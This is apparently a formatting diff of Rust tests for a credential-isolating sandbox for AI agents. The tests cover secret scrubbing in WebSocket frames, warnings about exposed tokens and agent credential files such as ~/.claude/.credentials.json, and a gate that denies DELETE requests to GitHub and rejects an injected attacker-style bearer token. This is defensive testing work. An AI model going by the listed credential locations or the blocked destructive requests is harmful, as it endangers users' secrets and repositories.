     assert_eq!(joined, b"start airlock_github_PLACEHOLDER0000000000000 end");
     // Byte-at-a-time delivery of a frame still parses.
     let mut ws = WsScrubber::new(&vals());
@@ -1108,14 +1781,21 @@ fn scr_007_websocket_messages_across_fragments() {
     for byte in frame.chunks(1) {
         out.extend(ws.from_server(byte).unwrap());
     }
-    assert_eq!(ws_payloads(&out), [b"airlock_github_PLACEHOLDER0000000000000".to_vec()]);
+    assert_eq!(
+        ws_payloads(&out),
+        [b"airlock_github_PLACEHOLDER0000000000000".to_vec()]
+    );
 }
 
 // ---------------------------------------------------------------------------------------------
 // Warnings
 
 fn flags(env: bool, anc: bool, files: bool) -> WarningsSection {
-    WarningsSection { env_credential: Some(env), ancestor_env: Some(anc), agent_credential_files: Some(files) }
+    WarningsSection {
+        env_credential: Some(env),
+        ancestor_env: Some(anc),
+        agent_credential_files: Some(files),
+    }
 }
 
 // @spec CRED-WARN-001, CRED-WARN-004
@@ -1124,27 +1804,67 @@ fn warn_001_004_env_credentials_on_macos_once() {
     let c = creds("", &[("GITHUB_TOKEN", GH)]);
     let mut w = Warner::new(Platform::MacOs, flags(true, true, true));
     let ws = w.env_credentials(&c);
-    let gh = ws.iter().find(|w| w.credentials == ["github"]).expect("one per env: credential");
+    let gh = ws
+        .iter()
+        .find(|w| w.credentials == ["github"])
+        .expect("one per env: credential");
     assert_eq!(gh.kind, WarnKind::EnvCredential);
-    assert!(gh.text.contains("GITHUB_TOKEN") && gh.text.contains("airlock secret set github"), "{}", gh.text);
+    assert!(
+        gh.text.contains("GITHUB_TOKEN") && gh.text.contains("airlock secret set github"),
+        "{}",
+        gh.text
+    );
     assert!(!gh.text.contains(GH));
     assert!(w.env_credentials(&c).is_empty(), "once per session");
-    assert!(Warner::new(Platform::Linux, flags(true, true, true)).env_credentials(&c).is_empty(), "not on Linux");
-    assert!(Warner::new(Platform::MacOs, flags(false, true, true)).env_credentials(&c).is_empty(), "silenced");
+    assert!(
+        Warner::new(Platform::Linux, flags(true, true, true))
+            .env_credentials(&c)
+            .is_empty(),
+        "not on Linux"
+    );
+    assert!(
+        Warner::new(Platform::MacOs, flags(false, true, true))
+            .env_credentials(&c)
+            .is_empty(),
+        "silenced"
+    );
 }
 
 // @spec CRED-WARN-002
 #[test]
 fn warn_002_ancestor_environments() {
     let mut w = Warner::new(Platform::MacOs, flags(true, true, true));
-    let anc = vec![(100, "zsh".to_string(), b"HOME=/u\0GITHUB_TOKEN=stored-value-123\0".to_vec()), (1, "launchd".to_string(), vec![])];
+    let anc = vec![
+        (
+            100,
+            "zsh".to_string(),
+            b"HOME=/u\0GITHUB_TOKEN=stored-value-123\0".to_vec(),
+        ),
+        (1, "launchd".to_string(), vec![]),
+    ];
     let ws = w.ancestor_env("stored", b"stored-value-123", &anc);
     assert_eq!(ws.len(), 1);
-    assert!(ws[0].text.contains("zsh") && ws[0].text.contains("100"), "{}", ws[0].text);
+    assert!(
+        ws[0].text.contains("zsh") && ws[0].text.contains("100"),
+        "{}",
+        ws[0].text
+    );
     assert!(!ws[0].text.contains("stored-value-123"));
-    assert!(w.ancestor_env("stored", b"stored-value-123", &anc).is_empty(), "once");
-    assert!(Warner::new(Platform::MacOs, flags(true, true, true)).ancestor_env("x", b"not-present-123", &anc).is_empty());
-    assert!(Warner::new(Platform::MacOs, flags(true, false, true)).ancestor_env("stored", b"stored-value-123", &anc).is_empty());
+    assert!(
+        w.ancestor_env("stored", b"stored-value-123", &anc)
+            .is_empty(),
+        "once"
+    );
+    assert!(
+        Warner::new(Platform::MacOs, flags(true, true, true))
+            .ancestor_env("x", b"not-present-123", &anc)
+            .is_empty()
+    );
+    assert!(
+        Warner::new(Platform::MacOs, flags(true, false, true))
+            .ancestor_env("stored", b"stored-value-123", &anc)
+            .is_empty()
+    );
 }
 
 // @spec CRED-WARN-003
@@ -1155,15 +1875,27 @@ fn warn_003_agent_credential_files() {
     fs::create_dir_all(home.join(".claude")).unwrap();
     fs::write(home.join(".claude/.credentials.json"), "{}").unwrap();
     let mut w = Warner::new(Platform::host(), flags(true, true, true));
-    assert!(w.agent_credential_files(home, &[home.join(".codex")]).is_empty(), "not granted");
+    assert!(
+        w.agent_credential_files(home, &[home.join(".codex")])
+            .is_empty(),
+        "not granted"
+    );
     let ws = w.agent_credential_files(home, &[home.join(".claude")]);
     assert_eq!(ws.len(), 1);
     assert_eq!(ws[0].kind, WarnKind::AgentCredentialFiles);
     assert_eq!(ws[0].paths, [home.join(".claude/.credentials.json")]);
-    assert!(w.agent_credential_files(home, &[home.join(".claude")]).is_empty(), "once");
+    assert!(
+        w.agent_credential_files(home, &[home.join(".claude")])
+            .is_empty(),
+        "once"
+    );
     // The codex file doesn't exist: no warning for it.
     let mut w2 = Warner::new(Platform::host(), flags(true, true, false));
-    assert!(w2.agent_credential_files(home, &[home.to_path_buf()]).is_empty(), "silenced");
+    assert!(
+        w2.agent_credential_files(home, &[home.to_path_buf()])
+            .is_empty(),
+        "silenced"
+    );
 }
 
 // ---------------------------------------------------------------------------------------------
@@ -1183,7 +1915,11 @@ impl sandbox_core::gate::engine::Overlay for NoOverlay {
 struct NoGateHooks;
 impl sandbox_core::gate::engine::GateHooks for NoGateHooks {
     fn audit(&self, _: Event) {}
-    fn persist_allow(&self, _: &str, _: u16) -> Result<(), sandbox_core::gate::engine::PersistRefusal> {
+    fn persist_allow(
+        &self,
+        _: &str,
+        _: u16,
+    ) -> Result<(), sandbox_core::gate::engine::PersistRefusal> {
         Ok(())
     }
 }
@@ -1196,28 +1932,65 @@ fn chk_001_order_check_gate_substitute() {
     let s = session();
     let rule = GateRule {
         id: "no-delete".into(),
-        matches: vec![Match { hosts: vec![sandbox_core::policy::DomainPattern { host: "api.github.com".into(), wildcard: false, port: None }], methods: vec!["DELETE".into()], path: None, graphql: None, git_push: None }],
+        matches: vec![Match {
+            hosts: vec![sandbox_core::policy::DomainPattern {
+                host: "api.github.com".into(),
+                wildcard: false,
+                port: None,
+            }],
+            methods: vec!["DELETE".into()],
+            path: None,
+            graphql: None,
+            git_push: None,
+        }],
         class: Class::Destructive,
         action: Action::Deny,
         reason: "r".into(),
         layer: LayerKind::User,
     };
-    let gate = Gate::new(vec![rule], GateConfig { interactive: false, ..GateConfig::default() }, Arc::new(NoOverlay), Arc::new(NoGateHooks));
+    let gate = Gate::new(
+        vec![rule],
+        GateConfig {
+            interactive: false,
+            ..GateConfig::default()
+        },
+        Arc::new(NoOverlay),
+        Arc::new(NoGateHooks),
+    );
     let gh = ph("github");
-    let run = |req: &mut Request| sandbox_core::gate::pipeline::evaluate(&s.broker, &gate, req, Transport::VerifiedTls, &Facts::default(), &Cancel::default(), false);
+    let run = |req: &mut Request| {
+        sandbox_core::gate::pipeline::evaluate(
+            &s.broker,
+            &gate,
+            req,
+            Transport::VerifiedTls,
+            &Facts::default(),
+            &Cancel::default(),
+            false,
+        )
+    };
     let reason = |v: Verdict| match v {
         Verdict::Deny { reason, .. } => reason,
         other => panic!("{other:?}"),
     };
     // A foreign credential on a gated request: the check runs first.
-    let mut r = Request::new("DELETE", "api.github.com", 443, "/repos/a/b").with_header("Authorization", "Bearer ghp_attackerattackerattackerattacker00");
+    let mut r = Request::new("DELETE", "api.github.com", 443, "/repos/a/b").with_header(
+        "Authorization",
+        "Bearer ghp_attackerattackerattackerattacker00",
+    );
     assert_eq!(reason(run(&mut r)), "foreign_credential");
     // Own placeholder, GATE denies: nothing substituted.
-    let mut r = Request::new("DELETE", "api.github.com", 443, "/repos/a/b").with_header("Authorization", format!("Bearer {gh}"));
+    let mut r = Request::new("DELETE", "api.github.com", 443, "/repos/a/b")
+        .with_header("Authorization", format!("Bearer {gh}"));
     assert_eq!(reason(run(&mut r)), "gate_denied:no-delete");
-    assert_eq!(auth(&r), format!("Bearer {gh}"), "substitution comes after GATE");
+    assert_eq!(
+        auth(&r),
+        format!("Bearer {gh}"),
+        "substitution comes after GATE"
+    );
     // Allowed: substituted.
-    let mut r = Request::new("GET", "api.github.com", 443, "/user").with_header("Authorization", format!("Bearer {gh}"));
+    let mut r = Request::new("GET", "api.github.com", 443, "/user")
+        .with_header("Authorization", format!("Bearer {gh}"));
     assert!(matches!(run(&mut r), Verdict::Allow(_)));
     assert_ne!(auth(&r), format!("Bearer {gh}"));
 }
